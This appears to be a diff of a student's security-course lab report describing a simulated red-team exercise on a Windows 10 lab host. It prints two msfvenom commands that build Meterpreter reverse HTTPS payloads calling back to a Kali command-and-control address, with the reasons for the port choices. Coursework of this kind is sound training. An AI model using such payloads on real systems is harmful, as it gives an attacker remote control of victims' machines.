@@ -1,5 +1,12 @@
 # SEC 335 - Week 6 - 10/04/2026
 
+**Date:** October 4, 2026
+**Tester:** Christopher Lavalette
+**Target Host:** DESKTOP-64LA2VE (Windows 10)
+**Attacker/C2 Host:** Kali Linux — 10.0.17.34
+**Target User:** `DESKTOP-64LA2VE\champuser`
+**Objective:** Simulate a Red Team operation involving initial access, host reconnaissance, data staging and exfiltration, local privilege escalation, and detection analysis.
+
 # Executive Summary
 
 This assessment simulated a Red Team operation against a Windows 10 host. The exercise covered payload development, initial access, host enumeration, data staging, non-HTTP/HTTPS data exfiltration, local privilege escalation, Volume Shadow Copy access, and Windows Sysmon log analysis.
@@ -30,7 +37,7 @@ The assessment was divided into five phases:
 
 ## Objective
 
-Create two Meterpreter reverse HTTPS payloads and configure a listener for the first payload.
+Create and explain the options used to create a RAT and set up a listener.
 
 ## RAT 1
 
@@ -42,7 +49,7 @@ This screenshot shows `rat1.exe` being created with the following command:
 msfvenom -p windows/x64/meterpreter/reverse_https LHOST=10.0.17.34 LPORT=12001 -f exe -o rat1.exe
 ```
 
-The payload uses Meterpreter's reverse HTTPS transport and connects back to the Kali host on port `12001`.
+The first RAT used the `windows/x64/meterpreter/reverse_https` payload. The Kali C2 address `10.0.17.34` was selected as `LHOST` because it was the address the Windows target needed to connect back to. Port `12001` was selected because the assignment required the payload to use a port of at least 12000, avoiding any possible port conflicts and bypassing some restrictions of attempting to use a lower port which might be picked up on by the system over security reasons. 
 
 ## RAT 2
 
@@ -54,7 +61,8 @@ This screenshot shows `rat2.exe` being created with the following command:
 msfvenom -p windows/x64/meterpreter/reverse_https LHOST=10.0.17.34 LPORT=12002 -f exe -o rat2.exe
 ```
 
-A second RAT was created using port `12002` as the alternate payload configuration.
+The second RAT used the same payload and C2 address but used port `12002` to provide a second independently configured RAT as required by the assignment. `120021 was used, because the assignment required the payload to use a port of at least 12000, avoiding any possible port conflicts and bypassing some restrictions of attempting to use a lower port which might be picked up on by the system over security reasons. 
+
 
 ## Setting Up the Listener
 
